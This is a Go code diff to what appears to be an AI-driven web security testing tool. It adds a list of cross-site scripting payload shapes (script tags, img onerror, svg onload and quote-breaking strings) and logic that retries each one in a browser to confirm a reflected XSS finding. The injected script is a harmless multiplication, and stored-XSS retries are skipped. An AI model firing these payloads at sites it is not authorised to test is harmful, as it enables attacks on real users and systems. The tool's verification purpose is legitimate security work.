@@ -272,6 +272,64 @@ func Browser() (string, error) {
 	return "", errors.New("no Chrome or Chromium is installed. Report it as a lead for the user to check by hand")
 }
 
+// xssLadder: payload shapes prove_xss retries by itself when the model's first shape doesn't run, in the same
+// parameter the model used. Bounded and ordered: plain contexts first, then context breaks.
+var xssLadder = []string{
+	"<script>{{osm}}</script>",
+	"<img src=x onerror={{osm}}>",
+	"<svg onload={{osm}}>",
+	"<details open ontoggle={{osm}}>",
+	"</script><script>{{osm}}</script>",
+	"</script><svg onload={{osm}}>",
+	"'\";{{osm}};//",
+	"\" onmouseover=\"{{osm}}",
+	"' onmouseover='{{osm}}",
+}
+
+// ladderURLs puts each ladder payload into the query parameter (or fragment) that held the marker, skipping the
+// shape the model already tried. Nil when the marker isn't in a parameter value osm can swap whole.
+func ladderURLs(viewURL string) []string {
+	u, err := url.Parse(viewURL)
+	if err != nil {
+		return nil
+	}
+	q := u.Query()
+	key := ""
+	for k, vs := range q {
+		for _, v := range vs {
+			if strings.Contains(v, marker) {
+				key = k
+			}
+		}
+	}
+	var out []string
+	seen := map[string]bool{}
+	for _, payload := range xssLadder {
+		v := *u
+		if key != "" {
+			nq := u.Query()
+			if strings.Contains(nq.Get(key), payload) {
+				continue
+			}
+			nq.Set(key, payload)
+			v.RawQuery = nq.Encode()
+		} else if strings.Contains(u.Fragment, marker) {
+			if strings.Contains(u.Fragment, payload) {
+				continue
+			}
+			v.Fragment = payload
+			v.RawFragment = ""
+		} else {
+			return nil
+		}
+		if s := v.String(); !seen[s] {
+			seen[s] = true
+			out = append(out, s)
+		}
+	}
+	return out
+}
+
 // proveXSS opens viewURL in a real browser as victim, with a script in place of the marker: in the address itself
 // (reflected), or in a request the attacker sends first (stored). The script multiplies two numbers; only a page that ran
 // it shows the product.
@@ -340,6 +398,25 @@ func (t *Tools) proveXSS(ctx context.Context, victimName, viewURL, attackerName,
 	}
 	text += "\n\n--- the page, as " + victimName + "\n" + excerpt(brief(page), script)
 	where, got, left, err := t.browse(ctx, chrome, victim, view)
+	ladderTried := 0
+	ladderPayload := ""
+	if err == nil && got != want && where == origin(view) {
+		if stored {
+			text += "\n\n--- payload ladder skipped: a stored proof would write to the target again for every shape"
+		} else {
+			for _, cand := range ladderURLs(viewURL) {
+				ladderTried++
+				candView, _, _ := place(cand, "", script)
+				w2, g2, l2, e2 := t.browse(ctx, chrome, victim, candView)
+				if e2 == nil && g2 == want {
+					where, got, left, err = w2, g2, l2, e2
+					view = candView
+					ladderPayload = cand
+					break
+				}
+			}
+		}
+	}
 	v := evidence.Verdict{Claim: "XSS: a script in the address runs for whoever opens GET " + viewURL}
 	if stored {
 		v.Claim = fmt.Sprintf("Stored XSS: a script %s puts in %s %s runs for %s at GET %s", attackerName, method, rawURL, victimName, viewURL)
@@ -364,8 +441,14 @@ func (t *Tools) proveXSS(ctx context.Context, victimName, viewURL, attackerName,
 		}
 	}
 	head := "NOT PROVEN: " + v.Reason
+	if ladderTried > 0 && !v.OK {
+		head += fmt.Sprintf(" osm also retried %d payload shapes by itself in the same parameter; none ran.", ladderTried)
+	}
 	if v.OK {
 		head = fmt.Sprintf("PROVEN: %s\nThe browser ran %s and got %s.", v.Claim, script, got)
+		if ladderPayload != "" {
+			head += "\nThe model's first payload didn't run; osm's payload ladder proved it with: " + ladderPayload
+		}
 		if stored {
 			head += " The script is still stored: tell the user where, so they can remove it."
 			t.report(ctx, attacker, method, send, sent, v.Claim, head+"\n\n"+text)
